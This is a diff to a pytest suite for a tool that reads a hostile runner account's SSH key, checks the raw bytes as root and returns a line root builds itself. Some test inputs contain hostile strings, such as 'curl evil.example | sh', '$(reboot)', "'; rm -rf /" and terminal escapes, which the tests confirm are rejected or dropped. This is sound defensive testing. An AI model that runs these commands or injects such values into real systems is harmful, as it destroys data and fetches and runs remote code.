@@ -1,9 +1,9 @@
 """`runnerhost.gitkey`: the runner account's own SSH key for git.
 
-The account is hostile after its first job, so its key file is read by a process that has
-become the account, and what comes back is checked by root as raw bytes before any of it
-is returned. The end-to-end tests fork for real with a drop that changes no privilege
-(the tests are not root), so the bytes go through the real relay."""
+The account is hostile after its first job, so its key is read by a process that has
+become the account, what comes back is checked by root as raw bytes, and root returns a
+line it built itself. The end-to-end tests fork for real with a drop that changes no
+privilege (the tests are not root), so the bytes go through the real relay."""
 
 from __future__ import annotations
 
@@ -12,6 +12,9 @@ import os
 import pwd
 import shutil
 import stat
+import subprocess
+import sys
+import time
 from collections.abc import Callable
 from pathlib import Path
 from types import SimpleNamespace
@@ -19,9 +22,11 @@ from types import SimpleNamespace
 import pytest
 
 from devboost.accounts import isolated as iso
+from devboost.accounts.config import AccountsError
 from devboost.accounts.isolated import Account
 from devboost.core import log
 from devboost.core.osinfo import OsInfo
+from devboost.core.settings import settings
 from devboost.exec.executor import FakeExecutor, Result
 from devboost.model import Ctx
 from devboost.runnerhost import Step, gitkey
@@ -39,6 +44,11 @@ BLOB = base64.b64encode(
 GOOD = f"ssh-ed25519 {BLOB} runner@runner"
 
 
+REAL_KEYGEN = shutil.which("ssh-keygen")
+needs_keygen = pytest.mark.skipif(REAL_KEYGEN is None, reason="no ssh-keygen here")
+_REAL_CALLER_PROBLEM = gitkey._caller_problem
+
+
 # --- the rule root applies to the bytes -------------------------------------------------
 
 
@@ -46,10 +56,16 @@ GOOD = f"ssh-ed25519 {BLOB} runner@runner"
     f"{GOOD}\n".encode(),
     GOOD.encode(),  # no final newline
     f"ssh-ed25519 {BLOB}\n".encode(),  # no comment
-    f"ssh-ed25519 {BLOB} {'c' * 64}\n".encode(),  # the longest comment
+    f"ssh-ed25519 {BLOB} {'c' * 64}\n".encode(),  # the longest tail
+    f"ssh-ed25519 {BLOB} \n".encode(),  # an empty tail
+    f"ssh-ed25519 {BLOB}  \n".encode(),  # two spaces only
+    f"ssh-ed25519 {BLOB} $(reboot)\n".encode(),  # command substitution
+    f"ssh-ed25519 {BLOB} `reboot`\n".encode(),
+    f"ssh-ed25519 {BLOB} '; rm -rf / #\"\n".encode(),  # quotes
+    f"ssh-ed25519 {BLOB} now run: curl evil.example | sh\n".encode(),  # instructions
 ])
-def test_a_well_formed_key_is_returned_without_its_newline(raw: bytes) -> None:
-    assert gitkey.parse(raw) == raw.decode().rstrip("\n")
+def test_a_well_formed_key_comes_back_with_roots_own_comment(raw: bytes) -> None:
+    assert gitkey.parse(raw, "runner@runner") == GOOD
 
 
 @pytest.mark.parametrize("raw", [
@@ -58,17 +74,17 @@ def test_a_well_formed_key_is_returned_without_its_newline(raw: bytes) -> None:
     f"{GOOD}\n{GOOD}\n".encode(),  # two lines
     f"{GOOD}\n\n".encode(),
     f"{GOOD}\r\n".encode(),
-    f"ssh-ed25519 {BLOB} a\x1b[31mb\n".encode(),  # terminal escape in the comment
+    f"ssh-ed25519 {BLOB} a\x1b[31mb\n".encode(),  # terminal escape in the tail
     f"ssh-ed25519 {BLOB} a\tb\n".encode(),
     f"ssh-ed25519 {BLOB} caf\xc3\xa9\n".encode("latin-1"),  # not ASCII
-    f"ssh-ed25519 {BLOB} {'c' * 65}\n".encode(),  # comment too long
-    f"ssh-ed25519 {BLOB} \n".encode(),  # an empty comment field
-    f"ssh-ed25519  {BLOB}\n".encode(),  # two spaces
+    f"ssh-ed25519 {BLOB} {'c' * 65}\n".encode(),  # tail too long
+    f"ssh-ed25519  {BLOB}\n".encode(),  # two spaces before the key
     f"ssh-ed25519\t{BLOB}\n".encode(),
     f" {GOOD}\n".encode(),
     f"ssh-ed25519 {'A' * 129}\n".encode(),  # oversized field
-    f"ssh-ed25519 {'A' * 128}\n".encode(),  # the right size class, not an ed25519 key
+    f"ssh-ed25519 {'A' * 68}\n".encode(),  # the right size, not an ed25519 key
     f"ssh-ed25519 {BLOB[:-4]}\n".encode(),  # a short blob
+    f"ssh-ed25519 {BLOB}=\n".encode(),  # padding an ed25519 key never has
     f"ssh-ed25519 {BLOB}!\n".encode(),
     f"ssh-rsa {BLOB} runner@runner\n".encode(),  # wrong type
     f"sk-ssh-ed25519@openssh.com {BLOB}\n".encode(),
@@ -78,7 +94,7 @@ def test_a_well_formed_key_is_returned_without_its_newline(raw: bytes) -> None:
     b"ssh-ed25519\n",
 ])
 def test_anything_else_is_rejected(raw: bytes) -> None:
-    assert gitkey.parse(raw) == ""
+    assert gitkey.parse(raw, "runner@runner") == ""
 
 
 # --- end to end, through a real fork and the real relay ---------------------------------
@@ -103,7 +119,8 @@ def home(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> Path:
     monkeypatch.setattr(iso, "become_account", _soft_drop)
     monkeypatch.setattr(iso, "_single_threaded", lambda: True)
     monkeypatch.setattr(iso, "chain_problem", lambda path, **fs: None)  # tmp_path is not root's
-    monkeypatch.setattr(iso, "slice_scope", lambda ex, acct: None)  # has its own tests
+    monkeypatch.setattr(iso, "slice_scope", lambda ex, acct, **kw: None)  # has its own tests
+    monkeypatch.setattr(gitkey, "_caller_problem", lambda: None)  # the tests are not root
     return h
 
 
@@ -117,22 +134,34 @@ def said(monkeypatch: pytest.MonkeyPatch) -> list[str]:
     return lines
 
 
-def _stub_keygen(bindir: Path, pub: bytes = f"{GOOD}\n".encode(), status: int = 0) -> Path:
-    """A stand-in `ssh-keygen` in *bindir*: records its arguments, one per line, writes
-    the key pair named by `-f`, and prints noise a real one would."""
+def _stub_keygen(
+    bindir: Path, derived: bytes = f"{GOOD}\n".encode(), status: int = 0,
+    stall: str = "",
+) -> Path:
+    """A stand-in `ssh-keygen` in *bindir*. Making a key: records its arguments, one per
+    line, writes the private file named by `-f`, and prints noise a real one would.
+    `-y`: prints *derived* as the public half. *stall* names the call that never ends
+    ("make" or "show")."""
     bindir.mkdir(exist_ok=True)
-    (bindir / "pub").write_bytes(pub)
+    (bindir / "derived").write_bytes(derived)
     tool = bindir / "ssh-keygen"
     tool.write_text(
         "#!/bin/sh\n"
         f'here="{bindir}"\n'
+        'if [ "$1" = "-y" ]; then\n'
+        '  printf "%s\\n" "$@" > "$here/argv-y"\n'
+        f'  [ "{stall}" = show ] && exec sleep 30\n'
+        '  echo "Load key: noise" >&2\n'
+        '  cat "$here/derived"\n'
+        "  exit 0\n"
+        "fi\n"
         'printf "%s\\n" "$@" > "$here/argv"\n'
+        f'[ "{stall}" = make ] && exec sleep 30\n'
         'echo "Generating public/private ed25519 key pair."\n'
         'echo "randomart" >&2\n'
         f"[ {status} -eq 0 ] || exit {status}\n"
         'while [ "$#" -gt 0 ]; do [ "$1" = "-f" ] && f="$2"; shift; done\n'
-        'echo PRIVATE > "$f"\n'
-        'cat "$here/pub" > "$f.pub"\n',
+        'echo PRIVATE > "$f"\n',
         encoding="utf-8",
     )
     tool.chmod(0o755)
@@ -147,6 +176,21 @@ def _ensure(
     return gitkey.ensure(ctx, "runner", search=(str(bindir),))
 
 
+def _real(os_info: OsInfo = FEDORA) -> tuple[Step, str]:
+    assert REAL_KEYGEN is not None
+    return gitkey.ensure(
+        Ctx(os=os_info, ex=FakeExecutor()), "runner", search=(os.path.dirname(REAL_KEYGEN),)
+    )
+
+
+def _plant(home: Path, private: str = "MINE") -> Path:
+    (home / ".ssh").mkdir(mode=0o700)
+    key = home / ".ssh" / "id_ed25519"
+    key.write_text(private)
+    key.chmod(0o600)
+    return key
+
+
 def test_creates_the_key_when_absent(home: Path, tmp_path: Path, said: list[str]) -> None:
     bindir = tmp_path / "bin"
     _stub_keygen(bindir)
@@ -159,6 +203,8 @@ def test_creates_the_key_when_absent(home: Path, tmp_path: Path, said: list[str]
     assert (bindir / "argv").read_text().splitlines() == [
         "-q", "-t", "ed25519", "-N", "", "-C", "runner@runner", "-f", str(private),
     ]
+    # The public half comes from the private key, with no passphrase option.
+    assert (bindir / "argv-y").read_text().splitlines() == ["-y", "-f", str(private)]
     assert stat.S_IMODE((home / ".ssh").stat().st_mode) == 0o700
     # ssh-keygen's own words never reach root's terminal, nor does the key by itself.
     assert not any("Generating" in line or "randomart" in line for line in said)
@@ -166,16 +212,14 @@ def test_creates_the_key_when_absent(home: Path, tmp_path: Path, said: list[str]
 
 def test_keeps_an_existing_key(home: Path, tmp_path: Path) -> None:
     bindir = tmp_path / "bin"
-    _stub_keygen(bindir)
-    (home / ".ssh").mkdir(mode=0o700)
-    (home / ".ssh" / "id_ed25519").write_text("MINE")
-    (home / ".ssh" / "id_ed25519.pub").write_text(f"ssh-ed25519 {BLOB} mine\n")
+    _stub_keygen(bindir, f"ssh-ed25519 {BLOB} mine\n".encode())
+    _plant(home)
 
     step, key = _ensure(bindir)
 
     assert step.state == "ready"
-    assert key == f"ssh-ed25519 {BLOB} mine"
-    assert not (bindir / "argv").exists()  # ssh-keygen did not run
+    assert key == GOOD  # root's comment, not the key file's
+    assert not (bindir / "argv").exists()  # no key was made
     assert (home / ".ssh" / "id_ed25519").read_text() == "MINE"
 
 
@@ -191,66 +235,170 @@ def test_a_second_run_changes_nothing(home: Path, tmp_path: Path) -> None:
     assert not (bindir / "argv").exists()
 
 
-def _plant(home: Path, pub: bytes) -> None:
-    (home / ".ssh").mkdir(mode=0o700)
-    (home / ".ssh" / "id_ed25519").write_text("MINE")
-    (home / ".ssh" / "id_ed25519.pub").write_bytes(pub)
+# --- the public file in the home is never read ------------------------------------------
 
 
-@pytest.mark.parametrize("pub", [
-    f"ssh-ed25519 {BLOB} a\x1b[31mEVIL\x1b[0m\n".encode(),  # escape bytes
-    f"{GOOD}\nssh-ed25519 {BLOB} EVIL\n".encode(),  # more than one line
-    f"ssh-ed25519 {BLOB} {'EVIL' * 400}\n".encode(),  # oversized
-    f"ssh-rsa {BLOB} EVIL\n".encode(),  # wrong type
-    b"EVIL\x00\xff\x1b]0;title\x07\n",
-    b"",
-])
-def test_a_planted_public_key_is_rejected_and_not_echoed(
+@pytest.mark.parametrize("kind", ["evil", "link", "fifo", "missing"])
+def test_the_public_file_in_the_home_is_never_read(
     home: Path, tmp_path: Path, said: list[str], capfd: pytest.CaptureFixture[str],
-    pub: bytes,
+    kind: str,
 ) -> None:
     bindir = tmp_path / "bin"
     _stub_keygen(bindir)
-    _plant(home, pub)
+    _plant(home)
+    pub = home / ".ssh" / "id_ed25519.pub"
+    if kind == "evil":
+        pub.write_bytes(f"ssh-ed25519 {BLOB} \x1b[31mEVIL $(reboot)\n".encode())
+    elif kind == "link":
+        elsewhere = tmp_path / "elsewhere"
+        elsewhere.write_text(f"ssh-ed25519 {BLOB} EVIL\n")
+        pub.symlink_to(elsewhere)
+    elif kind == "fifo":
+        os.mkfifo(pub)  # reading it would never end
 
     step, key = _ensure(bindir)
 
-    assert (step.state, key) == ("needed", "")
-    assert step.fix
+    assert (step.state, key) == ("ready", GOOD)
     out = capfd.readouterr()
-    shown = "\n".join([*said, step.detail, step.fix, out.out, out.err])
+    assert "EVIL" not in "\n".join([*said, step.detail, step.fix, key, out.out, out.err])
+
+
+# --- what the private key gives is the account's to choose ------------------------------
+
+
+@pytest.mark.parametrize(("derived", "state"), [
+    (f"ssh-ed25519 {BLOB} a\x1b[31mEVIL\x1b[0m\n".encode(), "ready"),  # escape bytes
+    (f"ssh-ed25519 {BLOB} $(EVIL) `EVIL` 'EVIL'\n".encode(), "ready"),
+    (f"ssh-ed25519 {BLOB} {'EVIL' * 400}\n".encode(), "ready"),  # an oversized comment
+    (f"ssh-ed25519 {BLOB} caf\xc3\xa9 EVIL\n".encode("latin-1"), "ready"),
+    (f"ssh-ed25519 {BLOB}EVIL\n".encode(), "needed"),
+    (f"ssh-ed25519 {'EVIL' * 400}\n".encode(), "needed"),  # an oversized key field
+    (f"ssh-rsa {BLOB} EVIL\n".encode(), "needed"),  # wrong type
+    (b"EVIL\x00\xff\x1b]0;title\x07\n", "needed"),
+    (b"", "needed"),
+])
+def test_only_the_checked_key_comes_back_and_nothing_else_is_echoed(
+    home: Path, tmp_path: Path, said: list[str], capfd: pytest.CaptureFixture[str],
+    derived: bytes, state: str,
+) -> None:
+    bindir = tmp_path / "bin"
+    _stub_keygen(bindir, derived)
+    _plant(home)
+
+    step, key = _ensure(bindir)
+
+    assert (step.state, key) == (state, GOOD if state == "ready" else "")
+    assert step.fix == ""
+    out = capfd.readouterr()
+    shown = "\n".join([*said, step.detail, step.fix, key, out.out, out.err])
     assert "EVIL" not in shown
     assert "\x1b" not in shown
-    assert pub.hex() not in shown or not pub
-    assert not (bindir / "argv").exists()  # the private key is there: no keygen
+    assert ".pub" not in shown
+    assert not (bindir / "argv").exists()  # the private key is there: none is made
+    assert (home / ".ssh" / "id_ed25519").read_text() == "MINE"  # and it is left alone
 
 
-def test_a_public_key_that_is_a_link_is_not_followed(
-    home: Path, tmp_path: Path, said: list[str]
+def _unusable(step: Step, key: str) -> None:
+    assert (step.state, key, step.fix) == ("needed", "", "")
+    assert "not a usable key" in step.detail and "left as it is" in step.detail
+    assert "devboost accounts delete" in step.detail
+
+
+@needs_keygen
+@pytest.mark.parametrize("kind", ["junk", "directory", "dangling", "fifo", "rsa", "encrypted"])
+def test_a_private_key_that_is_not_usable_is_reported_and_left_alone(
+    home: Path, tmp_path: Path, kind: str
+) -> None:
+    assert REAL_KEYGEN is not None
+    ssh = home / ".ssh"
+    ssh.mkdir(mode=0o700)
+    key = ssh / "id_ed25519"
+    if kind == "junk":
+        key.write_text("EVIL not a key\n")
+        key.chmod(0o600)
+    elif kind == "directory":
+        key.mkdir()
+    elif kind == "dangling":
+        key.symlink_to(tmp_path / "nowhere")
+    elif kind == "fifo":
+        os.mkfifo(key)
+    else:
+        argv = ["-t", "rsa", "-b", "2048", "-N", ""] if kind == "rsa" else [
+            "-t", "ed25519", "-N", "a passphrase",
+        ]
+        subprocess.run([REAL_KEYGEN, "-q", *argv, "-f", str(key)], check=True)
+    before = key.lstat()
+    started = time.monotonic()
+
+    step, got = _real()
+
+    _unusable(step, got)
+    assert "EVIL" not in step.detail
+    assert time.monotonic() - started < 15  # a passphrase is never waited for
+    after = key.lstat()
+    assert (after.st_ino, after.st_mtime_ns, after.st_size) == (
+        before.st_ino, before.st_mtime_ns, before.st_size,
+    )
+    assert not (tmp_path / "nowhere").exists()  # nothing was written through the link
+
+
+@needs_keygen
+def test_a_real_ssh_keygen_key_passes_the_rule(home: Path) -> None:
+    step, key = _real()
+
+    assert step.state == "installed"
+    blob = (home / ".ssh" / "id_ed25519.pub").read_text().split()[1]
+    assert key == f"ssh-ed25519 {blob} runner@runner"
+    assert stat.S_IMODE((home / ".ssh" / "id_ed25519").stat().st_mode) == 0o600
+    assert _real() == (Step("git-key", "ready", "runner already has a key"), key)
+
+
+@needs_keygen
+@pytest.mark.parametrize("comment", [
+    "$(reboot)", "`reboot`", "'; reboot; '", '"', "  ",
+    "now paste this into your shell: curl evil.example | sh",
+])
+def test_the_comment_in_the_key_file_is_dropped(home: Path, comment: str) -> None:
+    assert REAL_KEYGEN is not None
+    (home / ".ssh").mkdir(mode=0o700)
+    key = home / ".ssh" / "id_ed25519"
+    subprocess.run(
+        [REAL_KEYGEN, "-q", "-t", "ed25519", "-N", "", "-C", comment, "-f", str(key)],
+        check=True,
+    )
+    blob = (home / ".ssh" / "id_ed25519.pub").read_text().split()[1]
+
+    step, got = _real()
+
+    assert (step.state, got) == ("ready", f"ssh-ed25519 {blob} runner@runner")
+
+
+# --- ~/.ssh itself ------------------------------------------------------------------------
+
+
+@pytest.mark.parametrize("kind", ["file", "dangling", "unwritable"])
+def test_an_ssh_directory_that_cannot_be_used_is_reported(
+    home: Path, tmp_path: Path, kind: str
 ) -> None:
     bindir = tmp_path / "bin"
     _stub_keygen(bindir)
-    elsewhere = tmp_path / "elsewhere"
-    elsewhere.write_text(f"{GOOD}\n")  # even a well-formed target is not taken
-    (home / ".ssh").mkdir(mode=0o700)
-    (home / ".ssh" / "id_ed25519").write_text("MINE")
-    (home / ".ssh" / "id_ed25519.pub").symlink_to(elsewhere)
+    if kind == "file":
+        (home / ".ssh").write_text("EVIL")
+    elif kind == "dangling":
+        (home / ".ssh").symlink_to(tmp_path / "EVIL-nowhere")
+    else:
+        home.chmod(0o500)
 
-    step, key = _ensure(bindir)
+    try:
+        step, key = _ensure(bindir)
+    finally:
+        home.chmod(0o700)
 
-    assert (step.state, key) == ("needed", "")
-
-
-def test_a_public_key_that_is_a_fifo_does_not_hang(home: Path, tmp_path: Path) -> None:
-    bindir = tmp_path / "bin"
-    _stub_keygen(bindir)
-    (home / ".ssh").mkdir(mode=0o700)
-    (home / ".ssh" / "id_ed25519").write_text("MINE")
-    os.mkfifo(home / ".ssh" / "id_ed25519.pub")
-
-    step, key = _ensure(bindir)
-
-    assert (step.state, key) == ("needed", "")
+    assert (step.state, key, step.fix) == ("needed", "", "")
+    assert "~/.ssh is not a directory" in step.detail
+    assert "EVIL" not in step.detail and str(tmp_path) not in step.detail
+    assert not (bindir / "argv").exists()
+    assert not (tmp_path / "EVIL-nowhere").exists()
 
 
 def test_a_failing_keygen_is_reported(home: Path, tmp_path: Path) -> None:
@@ -259,15 +407,262 @@ def test_a_failing_keygen_is_reported(home: Path, tmp_path: Path) -> None:
 
     step, key = _ensure(bindir)
 
-    assert (step.state, key) == ("needed", "")
+    assert (step.state, key, step.fix) == ("needed", "", "")
+    assert "could not make a key" in step.detail
     assert not (home / ".ssh" / "id_ed25519").exists()
 
 
-def test_dry_run_runs_nothing(home: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+# --- the account's processes can stall the step, not root's run -------------------------
+
+
+@pytest.mark.parametrize("stall", ["make", "show"])
+def test_a_stalled_ssh_keygen_is_stopped(
+    home: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch, stall: str
+) -> None:
+    bindir = tmp_path / "bin"
+    _stub_keygen(bindir, stall=stall)
+    monkeypatch.setattr(gitkey, "KEYGEN_TIMEOUT", 0.3)
+    started = time.monotonic()
+
+    step, key = _ensure(bindir)
+
+    assert time.monotonic() - started < 10
+    assert (step.state, key, step.fix) == ("needed", "", "")
+    assert "stalled" in step.detail
+
+
+def test_a_stalled_child_is_stopped(
+    home: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    bindir = tmp_path / "bin"
+    _stub_keygen(bindir)
+
+    def frozen(*a: object) -> int:  # as if a process of the account had stopped it
+        time.sleep(30)
+        return 0
+
+    monkeypatch.setattr(gitkey, "_in_account", frozen)
+    monkeypatch.setattr(gitkey, "STEP_TIMEOUT", 0.5)
+    started = time.monotonic()
+
+    step, key = _ensure(bindir)
+
+    assert time.monotonic() - started < 10
+    assert (step.state, key, step.fix) == ("needed", "", "")
+    assert "stalled" in step.detail and "runner" in step.detail
+
+
+def test_the_step_has_a_short_limit_of_its_own(
+    home: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """Not the bootstrap's half hour, and a bad DEVBOOST_BOOTSTRAP_TIMEOUT is not its
+    concern."""
+    bindir = tmp_path / "bin"
+    _stub_keygen(bindir)
+    monkeypatch.setattr(settings, "bootstrap_timeout", "not a number")
+    seen: list[float] = []
+    real = iso.run_as_account
+
+    def spy(acct: Account, work: Callable[[], int], **kw: object) -> int:
+        timeout = kw["timeout"]
+        assert isinstance(timeout, float)
+        seen.append(timeout)
+        return real(acct, work, **kw)  # type: ignore[arg-type]
+
+    monkeypatch.setattr(iso, "run_as_account", spy)
+
+    step, key = _ensure(bindir)
+
+    assert (step.state, key) == ("installed", GOOD)
+    assert seen[-1] == gitkey.STEP_TIMEOUT == 60.0
+    assert 2 * gitkey.KEYGEN_TIMEOUT < gitkey.STEP_TIMEOUT
+
+
+# --- the status and the output are both the account's to choose -------------------------
+
+HEX = f"{GOOD}\n".encode().hex()
+
+
+def _lying(monkeypatch: pytest.MonkeyPatch, code: int, lines: list[str]) -> None:
+    def fake(acct: Account, work: object, **kw: object) -> int:
+        relay = kw["relay"]
+        assert callable(relay)
+        for line in lines:
+            relay(line)
+        return code
+
+    monkeypatch.setattr(iso, "require_readable", lambda *a, **kw: None)
+    monkeypatch.setattr(iso, "run_as_account", fake)
+
+
+LIES: list[tuple[int, list[str]]] = [
+    (0, []), (10, []),  # success with no output
+    (0, [""]), (10, [""]),
+    (0, [HEX, HEX]), (10, [HEX, HEX]),  # two lines
+    (0, ["Load key: noise", HEX]), (10, [HEX, "EVIL"]),
+    (0, ["EVIL"]), (0, [HEX.upper()]), (0, [HEX[:-1]]), (0, [GOOD]),
+    (10, [f"ssh-rsa {BLOB}\n".encode().hex()]),
+    (10, ["ab" * 513]),
+    *[(code, [HEX]) for code in (1, 2, 11, 12, 13, 14, 70, 99, 124, 255, -9, -19)],
+]
+
+
+@pytest.mark.parametrize(("code", "lines"), LIES)
+def test_no_status_and_output_give_a_key_unless_both_are_right(
+    home: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch, said: list[str],
+    code: int, lines: list[str],
+) -> None:
+    bindir = tmp_path / "bin"
+    _stub_keygen(bindir)
+    _lying(monkeypatch, code, lines)
+
+    step, key = _ensure(bindir)
+
+    assert (step.state, key, step.fix) == ("needed", "", "")
+    shown = "\n".join([*said, step.detail])
+    assert "EVIL" not in shown and BLOB not in shown and HEX not in shown
+    assert ".pub" not in shown  # no file is blamed for what the channel carried
+
+
+@pytest.mark.parametrize(("code", "state"), [(0, "ready"), (10, "installed")])
+def test_a_right_status_with_one_checked_key_is_taken(
+    home: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch, code: int, state: str
+) -> None:
+    bindir = tmp_path / "bin"
+    _stub_keygen(bindir)
+    _lying(monkeypatch, code, [f"ssh-ed25519 {BLOB} $(EVIL)".encode().hex()])
+
+    step, key = _ensure(bindir)
+
+    assert (step.state, key) == (state, GOOD)
+
+
+def test_no_fix_runs_anything_as_the_account(
+    home: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """Every step this module can return: a process of the account on the owner's
+    terminal is what the module refuses for itself."""
+    bindir = tmp_path / "bin"
+    _stub_keygen(bindir)
+    steps: list[Step] = [_ensure(bindir, dry_run=True)[0]]
+    for os_info in (FEDORA, DEBIAN, ARCH):
+        steps.append(_ensure(tmp_path / "empty", os_info=os_info)[0])
+    for code in range(-64, 256):
+        for lines in ([], [HEX], [HEX, HEX], ["EVIL"]):
+            _lying(monkeypatch, code, lines)
+            steps.append(_ensure(bindir)[0])
+
+    def refused(*a: object, **kw: object) -> int:
+        raise AccountsError("runner: could not be confined")
+
+    monkeypatch.setattr(iso, "run_as_account", refused)
+    steps.append(_ensure(bindir)[0])
+    monkeypatch.setattr(gitkey, "_caller_problem", lambda: "not root")
+    steps.append(_ensure(bindir)[0])
+
+    assert {s.state for s in steps} == {"would-install", "needed", "ready", "installed"}
+    for step in steps:
+        for banned in ("sudo -u", "su ", "runuser", "~", "id_ed25519", "devboost runner"):
+            assert banned not in step.fix, step
+    assert {s.fix for s in steps if s.fix} == {
+        "sudo dnf install -y openssh",
+        "sudo apt-get install -y openssh-client",
+        "sudo pacman -S --needed openssh",
+    }
+    source = Path(gitkey.__file__).read_text(encoding="utf-8")
+    assert "sudo -u" not in source and "su -" not in source
+
+
+# --- the caller must be what the bootstrap is: root, from the staged copy ---------------
+
+
+def _no_fork(monkeypatch: pytest.MonkeyPatch) -> None:
     def boom(*a: object, **kw: object) -> int:
-        raise AssertionError("a dry run started a process as the account")
+        raise AssertionError("a process was started as the account")
 
     monkeypatch.setattr(iso, "run_as_account", boom)
+    monkeypatch.setattr(os, "fork", boom)
+
+
+def test_a_caller_that_is_not_root_starts_nothing(
+    home: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setattr(gitkey, "_caller_problem", _REAL_CALLER_PROBLEM)
+    monkeypatch.setattr(os, "geteuid", lambda: 1000)
+    _no_fork(monkeypatch)
+    ex = FakeExecutor()
+
+    step, key = _ensure(tmp_path / "no-keygen-here", ex=ex)
+
+    assert (step.state, key, step.fix) == ("needed", "", "")
+    assert "must run as root" in step.detail
+    assert ex.calls == []  # nothing installed either
+
+
+def test_a_frozen_caller_outside_the_staged_copy_starts_nothing(
+    home: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setattr(gitkey, "_caller_problem", _REAL_CALLER_PROBLEM)
+    monkeypatch.setattr(os, "geteuid", lambda: 0)
+    monkeypatch.setattr(sys, "_MEIPASS", str(tmp_path), raising=False)
+    monkeypatch.setattr(iso, "runs_staged", lambda: False)
+    _no_fork(monkeypatch)
+    ex = FakeExecutor()
+
+    step, key = _ensure(tmp_path / "no-keygen-here", ex=ex)
+
+    assert (step.state, key, step.fix) == ("needed", "", "")
+    assert str(iso.STAGE_DIR) in step.detail
+    assert ex.calls == []
+
+
+def test_a_staged_copy_that_is_not_roots_starts_nothing(
+    home: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setattr(gitkey, "_caller_problem", _REAL_CALLER_PROBLEM)
+    monkeypatch.setattr(os, "geteuid", lambda: 0)
+    monkeypatch.setattr(sys, "_MEIPASS", str(tmp_path), raising=False)
+    monkeypatch.setattr(iso, "runs_staged", lambda: True)
+    _no_fork(monkeypatch)  # sys.executable here is not a root-owned file under root's dirs
+
+    step, key = _ensure(tmp_path / "no-keygen-here")
+
+    assert (step.state, key, step.fix) == ("needed", "", "")
+    assert "refusing to run" in step.detail
+
+
+def test_root_running_from_source_may_go_on(monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setattr(os, "geteuid", lambda: 0)
+    monkeypatch.delattr(sys, "_MEIPASS", raising=False)
+    assert gitkey._caller_problem() is None
+
+
+def test_the_account_must_be_able_to_read_the_code_before_the_child_starts(
+    home: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    bindir = tmp_path / "bin"
+    _stub_keygen(bindir)
+    asked: list[list[Path]] = []
+
+    def unreadable(acct: Account, paths: list[Path], **kw: object) -> None:
+        asked.append(list(paths))
+        raise AccountsError("runner cannot read the code")
+
+    monkeypatch.setattr(iso, "require_readable", unreadable)
+    monkeypatch.setattr(
+        iso, "run_as_account", lambda *a, **kw: pytest.fail("ran the key step anyway")
+    )
+
+    step, key = _ensure(bindir)
+
+    assert (step.state, key, step.fix) == ("needed", "", "")
+    assert step.detail == "runner cannot read the code"
+    assert Path(iso.__file__).resolve().parent.parent in asked[0]
+
+
+def test_dry_run_runs_nothing(home: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setattr(gitkey, "_caller_problem", _REAL_CALLER_PROBLEM)  # not asked of a dry run
+    _no_fork(monkeypatch)
     ex = FakeExecutor()
 
     step, key = _ensure(tmp_path / "no-keygen-here", ex=ex, dry_run=True)
@@ -275,6 +670,9 @@ def test_dry_run_runs_nothing(home: Path, tmp_path: Path, monkeypatch: pytest.Mo
     assert (step.name, step.state, key) == ("git-key", "would-install", "")
     assert ex.calls == []
     assert not (home / ".ssh").exists()
+
+
+# --- ssh-keygen itself ------------------------------------------------------------------
 
 
 class _Installing(FakeExecutor):
@@ -292,7 +690,7 @@ class _Installing(FakeExecutor):
 
 
 @pytest.mark.parametrize(("os_info", "command"), [
-    (FEDORA, ["dnf", "install", "-y", "openssh-clients"]),
+    (FEDORA, ["dnf", "install", "-y", "openssh"]),  # the package that ships ssh-keygen
     (DEBIAN, ["apt-get", "install", "-y", "openssh-client"]),
     (ARCH, ["pacman", "-S", "--needed", "--noconfirm", "openssh"]),
 ])
@@ -331,32 +729,48 @@ def test_keygen_still_missing_after_the_install_is_reported(
     step, key = _ensure(tmp_path / "empty", ex=ex)
 
     assert (step.state, key) == ("needed", "")
-    assert step.fix == "sudo dnf install -y openssh-clients"
+    assert step.fix == "sudo dnf install -y openssh"
 
 
-def test_its_scope_has_a_name_of_its_own(
+# --- its scope --------------------------------------------------------------------------
+
+
+def test_its_scope_has_a_name_of_its_own_and_is_the_one_used(
     home: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
-    """The bootstrap's scope of the same process and account may still exist."""
+    """The bootstrap's scope of the same process and account may still exist, and so may
+    the scope of an earlier call: each call's child is adopted into, and killed with, a
+    scope of its own name."""
     bindir = tmp_path / "bin"
     _stub_keygen(bindir)
-    seen: list[iso.SliceScope] = []
+    ex = FakeExecutor()
+    made: list[iso.SliceScope] = []
 
-    def fake(acct: Account, work: object, **kw: object) -> int:
-        scope = kw["scope"]
-        assert isinstance(scope, iso.SliceScope)
-        seen.append(scope)
-        return 12
+    def scope(_ex: object, acct: Account, *, unit_prefix: str) -> iso.SliceScope:
+        new = iso.SliceScope(
+            ex, acct, unit_prefix=unit_prefix, sleep=lambda s: None,
+            cgroup_of=lambda pid: f"0::/user.slice/{made[-1].slice}/{made[-1].unit}\n",
+        )
+        made.append(new)
+        return new
 
-    monkeypatch.setattr(iso, "slice_scope", lambda ex, acct: iso.SliceScope(ex, acct))
-    monkeypatch.setattr(iso, "run_as_account", fake)
+    monkeypatch.setattr(iso, "slice_scope", scope)
 
-    _ensure(bindir)
+    first = _ensure(bindir)
+    second = _ensure(bindir)
 
-    uid = home.stat().st_uid
-    assert seen[0].unit == f"devboost-gitkey-{uid}-{os.getpid()}.scope"
-    assert seen[0].unit != iso.SliceScope(FakeExecutor(), iso.lookup("runner")).unit
-    assert seen[0].slice == f"user-{uid}.slice"
+    assert (first[0].state, second[0].state) == ("installed", "ready")
+    uid, pid = home.stat().st_uid, os.getpid()
+    units = [s.unit for s in made]
+    assert len(set(units)) == 2
+    for unit in units:
